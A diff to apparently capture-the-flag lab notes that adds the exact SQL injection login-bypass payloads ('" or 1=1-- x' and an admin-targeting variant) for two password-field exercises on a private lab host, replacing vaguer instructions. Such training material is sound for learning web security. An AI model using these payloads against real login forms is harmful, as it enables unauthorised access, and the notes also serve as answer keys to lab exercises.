@@ -1,7 +1,8 @@
 ## h 10.1
 ```bash
 #Open http://192.168.100.110/sql1/
-#Complete the password-field SQL injection exercise
+#Enter the following payload in the Password field and submit:
+" or 1=1-- x
 #Submit the returned flag on the platform
 ```
 
@@ -10,7 +11,8 @@
 ## h 10.2
 ```bash
 #Open http://192.168.100.110/sql2/
-#Complete the SQL injection exercise involving the MD5 password check
+#Enter the following payload in the Password field and submit:
+") or username='admin'-- x
 #Submit the returned flag on the platform
 ```
 
